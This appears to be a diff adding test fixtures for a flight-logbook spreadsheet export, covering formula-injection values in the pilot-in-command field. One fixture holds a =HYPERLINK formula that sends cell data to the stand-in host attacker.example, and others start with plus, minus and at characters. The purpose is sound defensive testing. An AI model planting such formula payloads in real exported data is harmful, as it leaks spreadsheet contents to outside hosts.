@@ -55,6 +55,22 @@ export const legWithEmptyOptionals: FlightLeg = {
   isSimulator: false,
 };
 
+/**
+ * Spreadsheet formula payload in a crew-name column. A PDF is untrusted
+ * input, and `pic` is copied out of it verbatim, so this is the shape of a
+ * real attack: the export opens in Excel and =HYPERLINK fires a request.
+ * See the neutraliseFormula note in src/lib/export/format.ts.
+ */
+export const legWithFormulaInPic: FlightLeg = {
+  ...legWithEmptyOptionals,
+  pic: '=HYPERLINK("http://attacker.example/?d="&A1,"payroll")',
+};
+
+/** The other three lead characters a spreadsheet treats as a formula. */
+export const legWithPlusLeadPic: FlightLeg = { ...legWithEmptyOptionals, pic: '+1-555-0100' };
+export const legWithMinusLeadPic: FlightLeg = { ...legWithEmptyOptionals, pic: '-MENASHE' };
+export const legWithAtLeadPic: FlightLeg = { ...legWithEmptyOptionals, pic: '@SUM(A1:A9)' };
+
 export const edgeCaseLegs: ReadonlyArray<{ name: string; leg: FlightLeg }> = [
   { name: 'comma in PIC', leg: legWithCommaInPic },
   { name: 'quote in PIC', leg: legWithQuoteInPic },
@@ -62,4 +78,8 @@ export const edgeCaseLegs: ReadonlyArray<{ name: string; leg: FlightLeg }> = [
   { name: 'unicode in PIC', leg: legWithUnicodePic },
   { name: 'very long PIC', leg: legWithLongRemark },
   { name: 'empty optionals', leg: legWithEmptyOptionals },
+  { name: 'formula in PIC', leg: legWithFormulaInPic },
+  { name: 'plus-lead PIC', leg: legWithPlusLeadPic },
+  { name: 'minus-lead PIC', leg: legWithMinusLeadPic },
+  { name: 'at-lead PIC', leg: legWithAtLeadPic },
 ];
